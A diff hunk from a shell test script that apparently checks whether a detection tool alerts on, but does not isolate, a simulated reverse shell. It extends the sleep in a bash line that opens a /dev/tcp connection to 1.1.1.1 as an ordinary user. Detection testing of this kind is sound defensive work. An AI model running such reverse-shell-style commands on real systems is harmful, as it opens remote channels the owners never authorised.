@@ -43,7 +43,7 @@ MH=$(getent passwd "$M" | cut -d: -f6)
 
 echo "== 1. an ordinary user: alerts, never a response" | tee -a "$OUT"
 m=$(mark)
-su "$M" -c "bash -c 'exec 0<>/dev/tcp/1.1.1.1/80; sleep 25; :'" 2>/dev/null &
+su "$M" -c "bash -c 'exec 0<>/dev/tcp/1.1.1.1/80; sleep 80; :'" 2>/dev/null &
 waitfor 90 bash -c "tail -n +$((m+1)) $EV | grep -q 'REVERSE SHELL'" \
   && ok "user's reverse shell -> alert" || no "user's reverse shell not seen in 90 s"
 isolated && no "a user's reverse shell isolated the machine" || ok "no isolation for a user's reverse shell"
